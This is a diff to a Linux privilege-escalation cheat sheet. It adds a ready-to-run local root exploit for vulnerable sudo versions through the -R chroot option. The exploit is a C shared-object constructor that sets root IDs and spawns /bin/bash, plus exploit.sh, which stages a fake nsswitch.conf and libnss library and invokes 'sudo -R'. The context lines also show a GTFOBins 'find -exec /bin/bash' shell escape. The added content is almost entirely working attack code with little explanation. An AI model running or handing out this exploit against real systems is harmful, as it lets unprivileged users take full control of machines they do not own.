@@ -17,7 +17,31 @@ find . -exec /bin/bash \; -quit (You can get the command using gtfobins.org)
 
 # Using sudo
 1.9.14 through 1.9.17 is vulnerable sudo versions
-sudo -l (To list the commands your current account is allowed to run through sudo)
+
+When a function is marked as a constructor that means as soon as the compiled version of code is loaded as a shared object it's going to run.
+library.c
+```
+#include <stdlib.h>
+#include <unistd.h>
+__attribute__((constructor)) void woot(void) {
+    setreuid(0,0);
+    setregid(0,0);
+    chdir("/");
+    execl("/bin/bash", "/bin/bash", NULL);
+}
+```
+exploit.sh
+```
+#!/bin/bash
+SRC_DIR=$(dirname "$(readlink -f "$0")")
+STAGE=$(mktemp -d /tmp/sudowoot.XXXXXX)
+cd "$STAGE" || exit 1
+mkdir -p woot/etc libnss_
+cp /etc/group woot/etc/group
+echo "passwd: /woot1337" > woot/etc/nsswitch.conf
+gcc -shared -fPIC -Wl,-init,woot -o libnss_/woot1337.so.2 "$SRC_DIR/library.c"
+sudo -R woot woot
+```
 
 
 # Using SUID
